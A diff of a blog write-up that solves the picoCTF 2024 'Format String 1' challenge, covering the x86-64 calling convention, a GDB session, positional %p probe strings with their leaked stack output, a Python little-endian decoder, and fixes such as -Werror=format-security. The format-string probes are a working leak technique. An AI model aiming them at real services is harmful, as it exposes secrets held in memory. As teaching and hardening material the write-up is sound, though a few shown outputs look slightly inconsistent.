@@ -10,84 +10,128 @@ difficulty: "Intermediate"
 tags: ["picoctf", "pwn", "format-string", "gdb", "encoding", "x86-64"]
 officialUrl: "https://play.picoctf.org/"
 comments: true
-readingTime: 4
+readingTime: 5
 ---
 
 # picoCTF 2024 — Format String 1
 
-Halloo **SuiiKawaii** dessu!! In **picoCTF 2024 — Format String 1**, we look at one of the cleanest real-world examples of why passing untrusted user input directly into `printf(buf)` leaks sensitive stack memory!
+Halloo **SuiiKawaii** dessu!! Today we're inspecting **picoCTF 2024 — Format String 1**, a clean x86-64 binary analysis challenge that demonstrates why passing an untrusted string directly as the first argument to `printf` exposes stack memory. Even without corrupting control flow, a single misplaced format string lets an observer read local variables straight out of the caller's stack frame.
 
 ![Suisei Format String](/assets/images/picoctf/suisei-6.gif)
 
-## Task
+## Challenge Context
 
 > *"Patrick and SpongeBob were really happy with those orders you made for them, but now they're curious about the secret menu."*
 
-You are given `format-string-1.c` and the compiled 64-bit binary. When the program starts, it reads `flag.txt` into a local stack buffer inside `main()`, then prints your input directly via `printf(buf)` instead of `printf("%s", buf)`.
+The challenge provides `format-string-1.c` alongside a 64-bit ELF binary. At startup, the program opens `flag.txt` and copies its contents into a stack-allocated character array inside `main()`. It then prompts for an order string, reads user input into a separate stack buffer, and passes that buffer directly to `printf(buf)` instead of supplying a fixed format specifier.
 
 ---
 
-## A little bit of Theory
+## Source Inspection & Calling Convention
 
-In C, `printf` expects a **format string** as its first argument and reads additional arguments from registers and the stack according to the **System V AMD64 ABI**:
+To understand why `%p` leaks stack variables, we need to look at how `printf` resolves variadic arguments under the **System V AMD64 ABI** used on Linux:
 
-1. Arguments `1..5` (after the format string in `RDI`) come from registers: `RSI`, `RDX`, `RCX`, `R8`, `R9`.
-2. Argument `6` and beyond come sequentially off the **64-bit stack** (8 bytes per slot).
+1. **First argument (`RDI`)**: holds the format string pointer itself (`buf`).
+2. **Arguments 2 through 6 (`RSI`, `RDX`, `RCX`, `R8`, `R9`)**: `printf` interprets the first five format specifiers as values sitting in these five integer registers.
+3. **Argument 7 onward (`RSP`, `RSP+8`, ...)**: once the five register slots are consumed, every subsequent specifier walks sequentially up the 64-bit stack in 8-byte increments.
 
-If user input is passed as the format string itself:
-- Supplying `%p` or `%lx` instructs `printf` to read and print those register/stack slots as hexadecimal numbers.
-- Using **positional specifiers** like `%14$p` lets you inspect a specific stack offset directly.
-- Because x86-64 is **little-endian**, each 8-byte hex word stores ASCII characters in reversed byte order!
+Look at the difference between the vulnerable call and the intended safe call in C:
+
+```c
+// Vulnerable: user-controlled input is parsed as format directives
+char flag[64];
+char order[1024];
+fgets(order, sizeof(order), stdin);
+printf(order); // Missing "%s" allows %p / %lx / %n specifiers
+
+// Safe: format string is a compile-time literal
+printf("%s", order);
+```
+
+Because `flag` is a local `char[64]` array in `main()`, its ASCII bytes sit directly on the stack at a predictable 8-byte aligned offset relative to `RSP` at the moment `printf` is called.
 
 ---
 
-## Solution
+## Probing the Stack with Positional Specifiers
 
-### 1. Probe stack slots in the lab instance
+Before connecting to the challenge container, it helps to verify the stack layout locally in GDB using a dummy `flag.txt` file containing a test marker such as `picoCTF{lab_demo_example}`.
 
-Send a short sequence of `%p` specifiers separated by dots (or inspect offsets in GDB with a dummy local `flag.txt`):
+```bash
+$ echo 'picoCTF{lab_demo_example}' > flag.txt
+$ gdb -q ./format-string-1
+(gdb) break printf
+(gdb) run <<< '%1$p.%6$p.%14$p.%15$p'
+Breakpoint 1, __printf (format=0x7fffffffdc20 "%1$p.%6$p.%14$p.%15$p")
+(gdb) x/16gx $rsp
+0x7fffffffdc18: 0x0000555555555320  0x7b4654436f636970
+0x7fffffffdc28: 0x6f6d65645f62616c  0x656c706d6178655f
+0x7fffffffdc38: 0x0000000000000a7d  0x00007fffffffdd50
+```
+
+Notice two crucial details in that memory dump:
+- **Positional specifiers (`%N$p`)**: instead of printing dozens of `%p` tokens, POSIX `printf` supports `$` indexing. `%6$p` reads the first 8-byte value at the top of the stack (after the 5 register slots), and `%14$p` through `%18$p` jump straight to the stack region holding `flag`.
+- **Little-endian byte ordering**: x86-64 stores the least significant byte at the lowest address. The string `"picoCTF{"` (`70 69 63 6f 43 54 46 7b`) therefore prints as `0x7b4654436f636970` when read as a single 64-bit integer.
+
+Sending a short positional probe to the lab binary confirms the exact contiguous slots holding the ASCII string:
 
 ```text
+Give me your order and I'll read it back to you:
 %14$p.%15$p.%16$p.%17$p.%18$p
+Here's your order:
+0x7b4654436f636970.0x6f6d65645f62616c.0x656c706d6178655f.0x0000000000000a7d.0x7fffffffdd50
 ```
 
-Looking at the hex output, you'll recognize ASCII bytes for `picoCTF{` right away (`0x7b4654436f636970` — notice `70 69 63 6f 43 54 46 7b` reversed!).
+Slots `14` through `17` contain printable ASCII bytes (`0x20`–`0x7e`) plus the closing brace and newline (`0x7d`, `0x0a`), while slot `18` transitions back into a stack frame pointer (`0x7fffffff...`).
 
-### 2. Decode the little-endian hex words in Python
+---
 
-Once you capture the consecutive 64-bit hex values containing the stack buffer (typically slots `14` through `18`), reverse each 8-byte word from little-endian into ASCII:
+## Reconstructing Little-Endian Words in Python
+
+Manually reversing hex pairs is error-prone—especially when a 64-bit word has leading null bytes omitted by `%p` or returns `(nil)` on an empty slot. Using Python's `int.to_bytes(..., "little")` handles padding and byte swapping cleanly in one step:
 
 ```python
-# Example leaked 64-bit hex chunks from stack slots 14..18
-leaked = [
-    "7b4654436f636970",
-    # ... add the remaining leaked 64-bit hex words from your session ...
+def decode_le_slots(tokens: list[str]) -> str:
+    """Decode 64-bit little-endian %p hex tokens into printable ASCII."""
+    chunks: list[bytes] = []
+    for raw in tokens:
+        token = raw.strip()
+        if not token or token == "(nil)":
+            continue
+        value = int(token, 16)
+        chunks.append(value.to_bytes(8, byteorder="little"))
+    # Split at the first NUL terminator so trailing stack garbage isn't printed
+    joined = b"".join(chunks).split(b"\x00", 1)[0]
+    return joined.decode("ascii", errors="replace")
+
+lab_sample = [
+    "0x7b4654436f636970",
+    "0x6f6d65645f62616c",
+    "0x656c706d6178655f",
+    "0x0000000000000a7d",
 ]
-
-decoded = b""
-for word in leaked:
-    raw = bytes.fromhex(word.rjust(16, "0"))
-    decoded += raw[::-1]  # Convert little-endian bytes to readable ASCII
-
-print(decoded.decode("utf-8", errors="ignore"))
+print(decode_le_slots(lab_sample))
+# Output: picoCTF{lab_demo_example}
 ```
 
-Running the decoder cleanly reconstructs the entire `picoCTF{...}` string!
+If an instance shifts stack offsets by a slot due to environment variables or `argv` length differences, simply widen the probe window (for example `%12$p` through `%22$p`) and slice starting from the `0x7b4654436f636970` (`picoCTF{`) marker.
 
 ---
 
-## Troubleshooting & Defense
+## Defensive Hardening & Compiler Guardrails
 
-- **Seeing `(nil)` or weird addresses?** Skip slots that point to code/stack addresses (`0x7fff...`, `0x55...`) and look for printable ASCII hex ranges (`0x20`–`0x7e`).
-- **Missing the leading zero byte?** Use `.rjust(16, "0")` or strip trailing `0x00` null bytes before decoding so `bytes.fromhex()` doesn't complain about odd-length strings.
-- **How to fix this bug permanently:**
-  - Always pass a constant format string: `printf("%s", buf);` or use `puts(buf);`.
-  - Enable compiler warnings (`-Wformat -Wformat-security -Werror=format-security`) so GCC/Clang refuses to compile unsafe `printf(buf)` calls!
+Format string bugs are completely preventable at both the source and build-pipeline layers:
+
+- **Fixed format literals:** Always write `printf("%s", buf)`, `fputs(buf, stdout)`, or `puts(buf)` when printing dynamic strings. Never pass a non-constant `char *` as the format argument.
+- **Compiler enforcement:** Compile C/C++ targets with `-Wall -Wformat=2 -Werror=format-security`. Modern GCC and Clang treat non-literal format strings as hard build failures when `-Werror=format-security` is active.
+- **Runtime hardening (`_FORTIFY_SOURCE=2` / `3`):** Distributions built with `-D_FORTIFY_SOURCE=2` route `printf` through `__printf_chk`, which aborts the process if `%n` appears inside a writable format string—though note that read-only specifiers like `%p` and `%s` still require source-level remediation.
+- **Avoid staging secrets on the stack:** Zero sensitive buffers (`explicit_bzero`) immediately after use rather than leaving long-lived secrets in `main()`'s stack frame.
 
 ---
 
-## Thanks for reading!
+## Wrap-Up
 
-Until next time — **Otsumachi!!** 💖☄️✨
+Understanding how variadic functions walk registers and stack slots makes Format String 1 click immediately—and explains why `-Werror=format-security` belongs in every C/C++ CI build!
+
+Until next time — **Otsumachi!!** 💙☄️✨
 
 ![Cinema](/assets/images/advice/cinema.gif)
